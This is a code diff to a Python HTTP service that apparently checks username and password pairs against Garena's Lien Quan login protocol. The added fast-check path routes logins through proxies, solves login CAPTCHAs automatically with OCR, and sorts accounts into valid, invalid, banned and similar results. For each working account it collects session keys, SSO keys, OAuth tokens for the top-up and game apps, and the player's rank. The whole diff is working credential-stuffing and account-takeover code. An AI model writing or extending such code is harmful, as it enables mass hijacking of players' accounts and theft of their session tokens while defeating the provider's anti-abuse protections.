@@ -335,10 +335,169 @@ def _resolve_http_tokens(eng, r: dict, proxy) -> None:
     r["session_key"] = http_sk
 
 
-def do_check(user: str, pw: str, info: bool, timeout: int, proxy) -> dict:
+def _do_check_fast(eng, user: str, pw: str, timeout: int, proxy) -> dict:
+    """Fast login + CMD 442/278/439 tokens (~1-3s) without slow CMD 342/account_security retries."""
+    t_sock = max(4, min(int(timeout or 8), 8))
+    if proxy and hasattr(eng, "_proxy_tcp_alive") and not eng._proxy_tcp_alive(proxy, timeout=3):
+        return {"account": user, "password": pw, "status": "PROXY_FAIL", "detail": "proxy tcp dead"}
+
+    sock = None
+    try:
+        eng._begin_check_context(user, pw, 0)
+        if proxy:
+            sock, _ = eng._connect_garena_via_proxy(proxy, t_sock)
+        else:
+            sock = eng._make_fast_socket(t_sock)
+            sock.connect((eng._resolve_host_ip(), eng.PORT))
+
+        rand_key = os.urandom(16)
+        sock.sendall(eng._build_frame(eng.CMD_LOGIN_PREPARE, eng._build_login_prepare(user, rand_key)))
+        hdr, body = eng._recv_cmd_frame(sock, eng.CMD_LOGIN_PREPARE, max_tries=5)
+        rc = hdr.get(5, 0)
+
+        if rc == 3 and getattr(eng, "ddddocr", None) is not None:
+            for _ in range(3):
+                ckey, ctext = eng._solve_garena_captcha(proxy_dict=eng._get_http_proxies(proxy))
+                if not ckey or not ctext or len(ctext) < 5:
+                    continue
+                sock.sendall(eng._build_frame(
+                    eng.CMD_LOGIN_PREPARE,
+                    eng._build_login_prepare(user, rand_key, captcha_key=ckey, captcha=ctext),
+                ))
+                hdr, body = eng._recv_cmd_frame(sock, eng.CMD_LOGIN_PREPARE, max_tries=5)
+                rc = hdr.get(5, 0)
+                if rc != 3:
+                    break
+
+        if rc != 0:
+            if rc in getattr(eng, "_PREPARE_HTTP_FALLBACK_CODES", (3, 101, 105, 174)) and getattr(eng, "HAS_REQUESTS", False):
+                try:
+                    sock.close()
+                except Exception:
+                    pass
+                sock = None
+                hr = eng._http_login_garena(user, pw, proxy=proxy, timeout=t_sock)
+                if hr.get("access_token") or hr.get("session_key"):
+                    out = {
+                        "account": user, "password": pw, "status": "HIT",
+                        "aov_access_token": hr.get("access_token") or "",
+                    }
+                    if hr.get("session_key"):
+                        out["_http_session_key"] = hr["session_key"]
+                    if hr.get("uid"):
+                        out["uid"] = hr["uid"]
+                    _resolve_http_tokens(eng, out, proxy)
+                    return out
+                ec = str(hr.get("error_code", "") or "")
+                em = str(hr.get("error", "") or "")
+                if ec in ("invalid_grant", "access_denied", "error_auth") or "password" in em.lower():
+                    return {"account": user, "password": pw, "status": "INVALID", "detail": f"HTTP_SAI_PASS ({ec or em})"}
+                if ec in ("account_not_exist", "error_account_not_exist"):
+                    return {"account": user, "password": pw, "status": "NOT_FOUND", "detail": em or ec}
+                if rc == 3:
+                    return {"account": user, "password": pw, "status": "CAPTCHA", "detail": em or ec}
+                return {"account": user, "password": pw, "status": "MISS", "detail": f"PREPARE={rc} {em or ec}"}
+
+            status_map = {
+                1: ("INVALID", f"WRONG_PASSWORD result={rc}"),
+                2: ("NOT_FOUND", f"ACCOUNT_NOT_EXIST result={rc}"),
+                3: ("CAPTCHA", f"PREPARE_CAPTCHA result={rc}"),
+                4: ("BANNED", f"USER_BANNED result={rc}"),
+                5: ("SEC_BANNED", f"SECURITY_BANNED result={rc}"),
+            }
+            st, dt = status_map.get(rc, ("MISS", f"PREPARE_FAIL result={rc}"))
+            return {"account": user, "password": pw, "status": st, "detail": dt}
+
+        prep_reply = eng._proto_decode(body)
+        rkey = eng._proto_get(prep_reply, 1, b"")
+        rdata = eng._proto_get(prep_reply, 2, b"")
+        if not rkey or not rdata:
+            return {"account": user, "password": pw, "status": "ERROR", "detail": "Empty LoginPrepareReply"}
+        prep_data = eng._proto_decode(eng.xtea_decrypt(rdata, rkey))
+        salt = eng._proto_get(prep_data, 1, b"")
+        vcode = eng._proto_get(prep_data, 2, b"")
+        salt = salt.decode("utf-8") if isinstance(salt, bytes) else salt
+        vcode = vcode.decode("utf-8") if isinstance(vcode, bytes) else vcode
+
+        login_body, xtea_key = eng._build_login(user, pw, salt, vcode)
+        sock.sendall(eng._build_frame(eng.CMD_LOGIN, login_body))
+        hdr, body = eng._recv_cmd_frame(sock, eng.CMD_LOGIN, max_tries=5)
+        rc = hdr.get(5, 0)
+        if rc != 0:
+            return {"account": user, "password": pw, "status": "INVALID", "detail": f"LOGIN_FAIL result={rc}"}
+
+        enc_reply = eng._proto_get(eng._proto_decode(body), 1, b"")
+        if not enc_reply:
+            return {"account": user, "password": pw, "status": "ERROR", "detail": "Empty LoginReply"}
+        reply_decoded = eng._proto_decode(eng.xtea_decrypt(enc_reply, xtea_key))
+        uid = eng._proto_get(reply_decoded, 1, 0)
+        sk_bytes = eng._proto_get(reply_decoded, 2, b"")
+        if not uid:
+            return {"account": user, "password": pw, "status": "ERROR", "detail": "UID=0 in reply"}
+
+        res = {
+            "account": user, "password": pw, "status": "HIT", "uid": uid,
+            "session_key": sk_bytes.hex() if isinstance(sk_bytes, bytes) else "",
+        }
+        if isinstance(sk_bytes, bytes) and len(sk_bytes) == 16:
+            sock.settimeout(4)
+            sso = eng._fetch_sso_key(sock, sk_bytes) or {}
+            if sso.get("sso_key"):
+                res["sso_key"] = str(sso["sso_key"]).strip()
+            st = eng._fetch_session_token(sock, sk_bytes) or {}
+            if st.get("session_token"):
+                res["session_token"] = str(st["session_token"]).strip()
+            s_url = eng._get_app_redirect_url(sock, sk_bytes, "https://sale.lienquan.garena.vn/login/callback")
+            if s_url and "code=" in s_url:
+                res["sale_code"] = s_url.split("code=", 1)[1].split("&", 1)[0]
+            k_url = eng._get_app_redirect_url(sock, sk_bytes, "https://kientuong.lienquan.garena.vn/auth/login/callback")
+            if k_url and "code=" in k_url:
+                res["kt_code"] = k_url.split("code=", 1)[1].split("&", 1)[0]
+            nap = eng._fetch_oauth_token(sock, sk_bytes, 10017) or {}
+            if nap.get("access_token"):
+                res["napthe_token"] = nap["access_token"]
+            aov = eng._fetch_oauth_token(sock, sk_bytes, getattr(eng, "LIEN_QUAN_APP_ID", 100054)) or {}
+            if aov.get("access_token"):
+                res["aov_access_token"] = aov["access_token"]
+
+        try:
+            sock.close()
+        except Exception:
+            pass
+        sock = None
+
+        if res.get("aov_access_token") and hasattr(eng, "_fetch_weekly_profile"):
+            try:
+                wk = eng._fetch_weekly_profile(res["aov_access_token"], proxy) or {}
+                if wk.get("name"):
+                    res["aov_name"] = wk["name"]
+                if wk.get("rank"):
+                    res["aov_rank"] = wk["rank"]
+                if wk.get("rank_stars") is not None:
+                    res["aov_rank_stars"] = wk["rank_stars"]
+            except Exception:
+                pass
+
+        _resolve_http_tokens(eng, res, proxy)
+        return res
+    except Exception as exc:
+        return {"account": user, "password": pw, "status": "ERROR", "detail": f"{type(exc).__name__}: {exc}"}
+    finally:
+        if sock is not None:
+            try:
+                sock.close()
+            except Exception:
+                pass
+
+
+def do_check(user: str, pw: str, info: bool, timeout: int, proxy, fast: bool = False) -> dict:
     eng = load_engine()
     if timeout <= 0:
         timeout = DEFAULT_TIMEOUT
+    if fast:
+        return _do_check_fast(eng, user, pw, timeout, proxy)
+    if proxy and hasattr(eng, "_proxy_tcp_alive") and not eng._proxy_tcp_alive(proxy, timeout=3):
+        return {"account": user, "password": pw, "status": "PROXY_FAIL", "detail": "proxy tcp dead"}
     r = eng.check_login(
         user, pw,
         timeout=int(timeout),
@@ -461,7 +620,8 @@ class Handler(BaseHTTPRequestHandler):
             return
 
         info_raw = _first(params, "info", "fetch_info", "full")
-        info = DEFAULT_INFO if info_raw == "" else _truthy(info_raw)
+        fast = info_raw.lower() == "fast" or _truthy(_first(params, "fast"))
+        info = False if fast else (DEFAULT_INFO if info_raw == "" else _truthy(info_raw))
 
         try:
             timeout = int(_first(params, "timeout", default=str(DEFAULT_TIMEOUT)) or DEFAULT_TIMEOUT)
@@ -476,7 +636,7 @@ class Handler(BaseHTTPRequestHandler):
 
         t0 = time.time()
         try:
-            r = do_check(user, pw, info, timeout, proxy)
+            r = do_check(user, pw, info, timeout, proxy, fast=fast)
         except Exception as exc:
             log("EXC", user, repr(exc)[:180])
             traceback.print_exc()
